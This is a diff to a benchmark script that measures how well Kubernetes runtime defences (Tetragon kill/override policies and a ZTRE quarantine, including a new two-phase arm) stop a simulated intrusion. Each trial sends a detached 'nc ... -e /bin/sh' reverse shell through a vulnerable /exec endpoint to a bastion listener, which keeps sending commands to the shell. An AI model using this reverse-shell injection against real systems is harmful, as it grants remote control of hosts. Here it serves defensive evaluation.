@@ -10,12 +10,17 @@
 #   sigkill   Tetragon kprobe tcp_connect + Sigkill  (namespace ztre-cmp)
 #   override  Tetragon LSM socket_connect + Override (namespace ztre-cmp)
 #   ztre      ZTRE contextual network quarantine     (namespace ztre-test)
+#   ztre2     ZTRE two-phase: label-triggered Tetragon LSM freeze (phase 1,
+#             deploy/two-phase/) followed by the Cilium quarantine (phase 2)
 #
-# Per trial: attacker connection established?, attacker session socket still
+# Per trial: attacker connection established?, how long the attacker could still
+# run commands (the listener sends "echo R<n>" every 100 ms through the shell and
+# records the last reply), attacker session socket still
 # present (forensic artifact), pod restarts / PID 1 unchanged, service HTTP
 # status, time until egress (target -> database) is actually dropped (polled up
-# to ISOLATE_CAP_S), residual ingress (probe -> target), and for ZTRE the time
-# until the quarantine label appears.
+# to ISOLATE_CAP_S), residual ingress (probe -> target), and for the ZTRE arms
+# the time until the quarantine label appears and the time until the Cilium
+# drop takes effect (TCP handshake from the probe pod fails).
 #
 # Prerequisites (see deploy/comparison/): ztre-cmp workload applied, ztre-cmp in
 # the agent's exclude_namespaces, no comparison TracingPolicy left applied.
@@ -37,9 +42,15 @@ OBSERVE_S=30
 ISOLATE_CAP_S=${ISOLATE_CAP_S:-60}
 # /proc/net/tcp remote address of the listener (little-endian IPv4 hex : port hex)
 SESSION_HEX=$(python3 -c 'import socket,sys; print(socket.inet_aton(sys.argv[1])[::-1].hex().upper()+":%04X"%int(sys.argv[2]))' "${BASTION_IP}" "${LISTEN_PORT}")
+# The reverse shell is detached (setsid, backgrounded) as a real attacker would do:
+# vulnerable-web kills /exec commands after 20 s, which would otherwise end the
+# session on its own and hide when the defence actually cut it.
+ATTACK_CMD="setsid nc ${BASTION_IP} ${LISTEN_PORT} -e /bin/sh >/dev/null 2>&1 &"
 CMP_NS=ztre-cmp
 ZTRE_NS=ztre-test
-DB_TARGET="database.ztre-test.svc.cluster.local:5432"
+# Egress target by ClusterIP: without DNS, a Tetragon EPERM shows up as such
+# instead of as a resolver timeout.
+DB_TARGET="$(kubectl get svc database -n ztre-test -o jsonpath='{.spec.clusterIP}'):5432"
 
 RUN_ID=$(date +%Y%m%d-%H%M%S)
 OUT="evidence/comparison/${RUN_ID}"
@@ -48,12 +59,14 @@ mkdir -p "$OUT"
 now_ms() { date +%s%3N; }
 say() { echo "[$(date -Iseconds)] $*" | tee -a "$OUT/run.log"; }
 
-arm_ns()       { [ "$1" = "ztre" ] && echo "$ZTRE_NS" || echo "$CMP_NS"; }
-arm_nodeport() { [ "$1" = "ztre" ] && echo 30080 || echo 30081; }
+is_ztre()      { case "$1" in ztre*) return 0 ;; *) return 1 ;; esac; }
+arm_ns()       { is_ztre "$1" && echo "$ZTRE_NS" || echo "$CMP_NS"; }
+arm_nodeport() { is_ztre "$1" && echo 30080 || echo 30081; }
 arm_policy()   {
     case "$1" in
         sigkill)  echo deploy/comparison/tetragon-sigkill.yaml ;;
         override) echo deploy/comparison/tetragon-override.yaml ;;
+        ztre2)    echo deploy/two-phase/tetragon-quarantine-freeze.yaml ;;
         *)        echo "" ;;
     esac
 }
@@ -87,30 +100,52 @@ wait_target() {
     return 1
 }
 
-# Listener on the bastion: records whether (and when) the attacker connected.
+# Listener on the bastion: records whether (and when) the attacker connected,
+# then drives the shell with "echo R<n>" every 100 ms and records the last reply,
+# i.e. until when the attacker could still run commands and read output.
 start_listener() {
     python3 - "$LISTEN_PORT" "$1" "$((ISOLATE_CAP_S + 10))" <<'PY' &
-import json, socket, sys, time
+import json, os, re, select, socket, sys, time
 port, out, secs = int(sys.argv[1]), sys.argv[2], float(sys.argv[3])
+now = lambda: int(time.time() * 1000)
+res = {"connected": False, "accept_ms": None, "replies": 0, "last_reply_ms": None, "eof_ms": None}
+def dump():
+    json.dump(res, open(out + ".tmp", "w")); os.replace(out + ".tmp", out)
 s = socket.socket(); s.setsockopt(socket.SOL_SOCKET, socket.SO_REUSEADDR, 1)
 s.bind(("0.0.0.0", port)); s.listen(1); s.settimeout(secs)
-res = {"connected": False, "accept_ms": None}
-json.dump(res, open(out, "w"))
+dump()
 try:
     conn, _ = s.accept()
-    res = {"connected": True, "accept_ms": int(time.time() * 1000)}
-    json.dump(res, open(out, "w"))   # record immediately; the runner may stop us later
-    conn.settimeout(secs)
-    try:
-        conn.recv(1)
-    except Exception:
-        pass
+    res.update(connected=True, accept_ms=now()); dump()   # the runner may stop us at any time
+    conn.setblocking(False)
+    buf, i, nxt, end = b"", 0, 0.0, time.time() + secs
+    while time.time() < end:
+        if time.time() >= nxt:
+            i += 1; nxt = time.time() + 0.1
+            try:
+                conn.send(b"echo R%d\n" % i)
+            except BlockingIOError:
+                pass
+            except OSError:
+                break
+        r, _, _ = select.select([conn], [], [], 0.05)
+        if not r:
+            continue
+        try:
+            d = conn.recv(4096)
+        except OSError:
+            break
+        if not d:
+            res["eof_ms"] = now(); dump(); break
+        buf += d
+        n = len(re.findall(rb"(?m)^R\d+$", buf))
+        if n > res["replies"]:
+            res.update(replies=n, last_reply_ms=now()); dump()
     conn.close()
 except socket.timeout:
     pass
 finally:
-    s.close()
-    json.dump(res, open(out, "w"))
+    s.close(); dump()
 PY
     LISTENER_PID=$!
     sleep 0.5
@@ -131,22 +166,16 @@ run_trial() {
 
     t0=$(now_ms)
     curl -s -o /dev/null --max-time 25 -G "http://${WORKER_IP}:${port}/exec" \
-        --data-urlencode "cmd=nc ${BASTION_IP} ${LISTEN_PORT} -e /bin/sh" &
+        --data-urlencode "cmd=${ATTACK_CMD}" &
     local curl_pid=$!
 
-    if [ "$arm" = "ztre" ]; then
+    if is_ztre "$arm"; then
         for i in $(seq 1 120); do
             lbl=$(kubectl get pod "$pod" -n "$ns" -o jsonpath='{.metadata.labels.ztre/quarantine}' 2>/dev/null)
             [ "$lbl" = "true" ] && { label_ms=$(( $(now_ms) - t0 )); break; }
             sleep 0.25
         done
     fi
-
-    sleep 5
-    # Attacker session = a socket in the pod still connected to the listener.
-    # (nc -e replaces itself with /bin/sh, so process names are unreliable.)
-    local sess
-    sess=$(kubectl exec -n "$ns" "$pod" -- cat /proc/net/tcp 2>/dev/null | grep -ic "$SESSION_HEX" | head -1 | tr -dc '0-9')
 
     # Poll residual egress (target -> database) until it is dropped or the cap passes.
     # Outcome: reachable | dropped (network cut) | denied (EPERM) | killed (SIGKILL)
@@ -157,11 +186,31 @@ run_trial() {
         egress=$(kubectl exec -n "$ns" "$pod" -- sh -c "timeout 3 wget -q -O /dev/null -T 2 http://${DB_TARGET} 2>&1; echo rc=\$?" 2>/dev/null | tr '\n' ' ')
         case "$egress" in
             *rc=143*|*rc=124*|*"timed out"*) outcome=dropped; blocked_ms=$(( $(now_ms) - t0 )); break ;;
-            *"not permitted"*)               outcome=denied; break ;;
-            *rc=137*|*Killed*)               outcome=killed; break ;;
+            *"not permitted"*)               outcome=denied; blocked_ms=$(( $(now_ms) - t0 )); break ;;
+            *rc=137*|*Killed*)               outcome=killed; blocked_ms=$(( $(now_ms) - t0 )); break ;;
         esac
         sleep 1
     done
+
+    # ZTRE arms: time until the Cilium drop (phase 2) is in force, seen from outside
+    # as a failing TCP handshake. A Tetragon socket freeze alone lets the kernel
+    # still complete the handshake, so this isolates the Cilium convergence time.
+    local cilium_ms="None"
+    if is_ztre "$arm"; then
+        while :; do
+            t=$(( $(now_ms) - t0 ))
+            [ "$t" -ge $(( ISOLATE_CAP_S * 1000 )) ] && break
+            if ! kubectl exec -n "$CMP_NS" cmp-probe -- nc -z -w 2 "$pod_ip" 8080 >/dev/null 2>&1; then
+                cilium_ms=$(( $(now_ms) - t0 )); break
+            fi
+            sleep 1
+        done
+    fi
+
+    # Attacker session = a socket in the pod still connected to the listener.
+    # (nc -e replaces itself with /bin/sh, so process names are unreliable.)
+    local sess
+    sess=$(kubectl exec -n "$ns" "$pod" -- cat /proc/net/tcp 2>/dev/null | grep -ic "$SESSION_HEX" | head -1 | tr -dc '0-9')
 
     local ingress http restarts phase pid1_after
     ingress=$(kubectl exec -n "$CMP_NS" cmp-probe -- sh -c "timeout 6 wget -q -O /dev/null -T 5 http://${pod_ip}:8080/healthz && echo open || echo blocked" 2>/dev/null | tail -1)
@@ -170,6 +219,8 @@ run_trial() {
     phase=$(kubectl get pod "$pod" -n "$ns" -o jsonpath='{.status.phase}' 2>/dev/null)
     pid1_after=$(kubectl exec -n "$ns" "$pod" -- cat /proc/1/stat 2>/dev/null | awk '{print $1":"$22}')
 
+    local t_end
+    t_end=$(now_ms)
     kill "$LISTENER_PID" "$curl_pid" 2>/dev/null; wait "$LISTENER_PID" "$curl_pid" 2>/dev/null
 
     python3 - "$lfile" "$OUT/trials.jsonl" <<EOF
@@ -180,12 +231,19 @@ rec = {
     "arm": "${arm}", "trial": ${n}, "pod": "${pod}",
     "attacker_connected": l["connected"],
     "attacker_connect_ms": (l["accept_ms"] - ${t0}) if l["connected"] else None,
+    "attacker_replies": l.get("replies", 0),
+    "attacker_last_reply_ms": (l["last_reply_ms"] - ${t0}) if l.get("last_reply_ms") else None,
+    # interactive window: accept -> last reply; "cut" if replies stopped >3 s before the trial ended
+    "attacker_interactive_ms": (l["last_reply_ms"] - l["accept_ms"]) if l.get("last_reply_ms") else None,
+    "attacker_cut": bool(l["connected"]) and (not l.get("last_reply_ms") or ${t_end} - l["last_reply_ms"] > 3000),
+    "attacker_eof": l.get("eof_ms") is not None,
     "quarantine_label_ms": ${label_ms},
     "attacker_session_socket_present": int("${sess}" or 0) > 0,
     "pod_phase": "${phase}", "restarts": int("${restarts}" or -1),
     "pid1_unchanged": "${pid1_before}" != "" and "${pid1_before}" == "${pid1_after}",
     "service_http_after": "${http}",
     "egress_blocked_ms": ${blocked_ms},
+    "cilium_drop_ms": ${cilium_ms},
     "egress_outcome": "${outcome}", "egress_raw": raw.strip(),
     "residual_egress_to_db": "${outcome}" == "reachable",
     "residual_ingress": "${ingress}" == "open",
@@ -225,6 +283,8 @@ for arm in dict.fromkeys(r["arm"] for r in rows):
     pct = lambda k: round(100 * sum(bool(r[k]) for r in rs) / len(rs), 1)
     lab = [r["quarantine_label_ms"] for r in rs if r["quarantine_label_ms"] is not None]
     bl = [r["egress_blocked_ms"] for r in rs if r["egress_blocked_ms"] is not None]
+    med = lambda k: (lambda v: st.median(v) if v else None)([r[k] for r in rs if r.get(k) is not None])
+    rng = lambda k: (lambda v: [min(v), max(v)] if v else None)([r[k] for r in rs if r.get(k) is not None])
     summary[arm] = {
         "trials": len(rs),
         "attacker_connected_pct": pct("attacker_connected"),
@@ -237,6 +297,13 @@ for arm in dict.fromkeys(r["arm"] for r in rows):
         "quarantine_label_ms_median": st.median(lab) if lab else None,
         "egress_blocked_ms_median": st.median(bl) if bl else None,
         "egress_blocked_within_cap_pct": round(100 * len(bl) / len(rs), 1),
+        "egress_blocked_ms_range": rng("egress_blocked_ms"),
+        "attacker_cut_pct": pct("attacker_cut"),
+        "attacker_interactive_ms_median": med("attacker_interactive_ms"),
+        "attacker_interactive_ms_range": rng("attacker_interactive_ms"),
+        "attacker_eof_pct": pct("attacker_eof"),
+        "cilium_drop_ms_median": med("cilium_drop_ms"),
+        "cilium_drop_ms_range": rng("cilium_drop_ms"),
         "egress_outcomes": {o: sum(r["egress_outcome"] == o for r in rs) for o in ("reachable", "dropped", "denied", "killed")},
     }
 json.dump(summary, open(sys.argv[2], "w"), indent=2)
